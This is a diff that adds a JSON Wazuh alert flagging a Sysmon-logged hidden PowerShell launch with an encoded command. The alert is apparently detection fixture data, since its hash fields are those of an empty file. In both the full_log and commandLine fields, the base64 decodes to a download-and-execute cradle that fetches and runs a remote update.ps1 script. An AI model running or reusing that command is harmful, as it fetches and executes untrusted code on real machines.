@@ -1,0 +1,49 @@
+{
+    "timestamp": "2025-02-09T03:14:22.431+0000",
+    "rule": {
+        "level": 12,
+        "description": "Sysmon - Suspicious Process - PowerShell with encoded command",
+        "id": "92101",
+        "mitre": {
+            "id": ["T1059.001", "T1027"],
+            "tactic": ["Execution", "Defense Evasion"],
+            "technique": ["PowerShell", "Obfuscated Files or Information"]
+        },
+        "groups": ["sysmon", "sysmon_process-anomalies"],
+        "firedtimes": 1
+    },
+    "agent": {
+        "id": "015",
+        "name": "WINS-D19",
+        "ip": "10.1.4.87"
+    },
+    "manager": {
+        "name": "wazuh-manager-01"
+    },
+    "id": "1707445462.284751",
+    "full_log": "Sysmon Event ID 1: Process Create. UtcTime: 2025-02-09 03:14:21.892. ProcessGuid: {A98DB417-5F21-67A8-1100-000000001400}. ProcessId: 7284. Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe. CommandLine: powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBzAGMAYQByAGYAcABvAG4AYwBoAG8ALgBjAG8AbQAvAHUAcABkAGEAdABlAC4AcABzADEAJwApAA==. CurrentDirectory: C:\\Users\\LISAWALKER\\Desktop\\. User: CORPNET\\LISAWALKER. ParentProcessGuid: {A98DB417-5F1E-67A8-0E00-000000001400}. ParentProcessId: 5192. ParentImage: C:\\Windows\\explorer.exe. ParentCommandLine: C:\\Windows\\explorer.exe",
+    "data": {
+        "win": {
+            "eventdata": {
+                "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                "commandLine": "powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBzAGMAYQByAGYAcABvAG4AYwBoAG8ALgBjAG8AbQAvAHUAcABkAGEAdABlAC4AcABzADEAJwApAA==",
+                "parentImage": "C:\\Windows\\explorer.exe",
+                "user": "CORPNET\\LISAWALKER",
+                "processId": "7284",
+                "parentProcessId": "5192",
+                "currentDirectory": "C:\\Users\\LISAWALKER\\Desktop\\",
+                "hashes": "SHA256=E3B0C44298FC1C149AFBF4C8996FB92427AE41E4649B934CA495991B7852B855,MD5=D41D8CD98F00B204E9800998ECF8427E",
+                "parentHashes": "SHA256=2F6294F9AA09F59A574B5DCD33BE54E16B39377984F3D5658CDA44950FA0F8FC"
+            },
+            "system": {
+                "eventID": "1",
+                "computer": "WINS-D19.corpnet.local",
+                "providerName": "Microsoft-Windows-Sysmon"
+            }
+        }
+    },
+    "decoder": {
+        "name": "windows_eventchannel"
+    },
+    "location": "EventChannel"
+}
